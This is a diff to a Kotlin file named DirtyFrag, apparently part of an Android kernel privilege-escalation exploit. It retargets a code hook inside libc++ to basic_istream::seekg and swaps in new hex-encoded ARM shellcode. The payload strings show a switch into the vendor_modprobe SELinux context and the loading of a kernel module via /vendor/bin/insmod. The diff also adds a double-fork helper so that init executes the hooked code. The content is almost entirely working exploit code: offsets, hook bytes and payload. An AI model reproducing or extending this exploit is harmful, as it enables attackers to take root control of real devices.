@@ -212,26 +212,28 @@ object DirtyFrag {
     // (armv7 swaps tls and child_tid) and the fact that the displaced
     // instructions are Thumb (`push {r4,lr}; mov r4,r0`).
     //
-    // Landing site is ostream::operator<<(bool) (vaddr 0x44371 -> entry 0x44370,
-    // 312 bytes) rather than seekg's 220: the real payload does not fit in 220,
-    // and both sites are in the same file page as sentry, so hook and payload
-    // are evicted together.
+    // Landing site is basic_istream<wchar_t>::seekg (vaddr 0x440b9 -> entry
+    // 0x440b8, 220 bytes).  It was briefly ostream::operator<<(bool) because the
+    // payload did not fit in 220, and that was wrong: the framework calls
+    // <<bool during app startup, so every process that started while the patch
+    // was live jumped into the payload and then into sentry+4 with a bool as the
+    // stream pointer -- measured 2026-11-05 19:57, SIGSEGV at fault addr 0x1
+    // (ldr r0,[r1] with r1 = 1).  The payload is now 216 bytes and fits.
     //
     // Built and verified by work/df32/build.sh (hook target, return branch, all
     // six adr targets and the write() length are asserted mechanically).
-    private const val STAGE2_PAYLOAD_OFF = 0x43370
-    private val STAGE2_HOOK = byteArrayOf(0x00, 0xf0.toByte(), 0x56, 0xb8.toByte())
+    private const val STAGE2_PAYLOAD_OFF = 0x430b8
+    private val STAGE2_HOOK =
+        byteArrayOf(0xff.toByte(), 0xf7.toByte(), 0xfa.toByte(), 0xbe.toByte())
     private const val STAGE2_PAYLOAD_HEX =
-        "9fb4c72700dfc8bbe02700df012835d16ff063001ca1c022c0f208020023a127" +
-        "7f0000df002829db11200021002200230024782700df002800d01fe06ff06300" +
-        "13a101220023a1277f0000df002812db0446204614a15ff01602042700df83b0" +
-        "17a000901ba001900020029014a0694600220b2700df0120f82700df9fbc10b5" +
-        "0446fff767bf00bf2f6465762f6466002f70726f632f73656c662f617474722f" +
-        "657865630000bf00753a723a76656e646f725f6d6f6470726f62653a73300000" +
-        "2f76656e646f722f62696e2f696e736d6f6400002f76656e646f722f6c69622f" +
-        "6c696262696e64657264656275672e736f0000bf"
-
-    fun hookLibcxx(ctx: Context): String = install(
+        "9fb4142700df01282bd16ff0630017a1c0220023a1277f0000df002821db1120" +
+        "0021002200230024782700df002818d16ff063000fa10122a1277f0000df13a1" +
+        "1622042700df83b016a000901aa001900020029013a0694600220b2700dff827" +
+        "00df9fbc10b5044600f0d0b82f6465762f6466002f70726f632f73656c662f61" +
+        "7474722f657865630000bf00753a723a76656e646f725f6d6f6470726f62653a" +
+        "733000002f76656e646f722f62696e2f696e736d6f6400002f76656e646f722f" +
+        "6c69622f6c696262696e64657264656275672e736f0000bf"
+fun hookLibcxx(ctx: Context): String = install(
         ctx, "probe", SENTRY_OFF, PROBE_HOOK, PROBE_PAYLOAD_OFF, hexToBytes(PROBE_PAYLOAD_HEX)
     )
 
@@ -363,6 +365,12 @@ object DirtyFrag {
     private external fun nativeReadViaHelper(
         helper: String, target: String, offset: Int
     ): ByteArray?
+
+    /** Double-fork so the grandchild is reparented to init; its exit is what
+     *  makes init's main thread log (and therefore call the hooked sentry). */
+    private external fun nativeSpawnOrphan(): Int
+
+    fun spawnOrphan(): Int = nativeSpawnOrphan()
 
     private external fun nativeSendEspViaHelper(
         encapPort: Int, spi: Int, senderPort: Int,
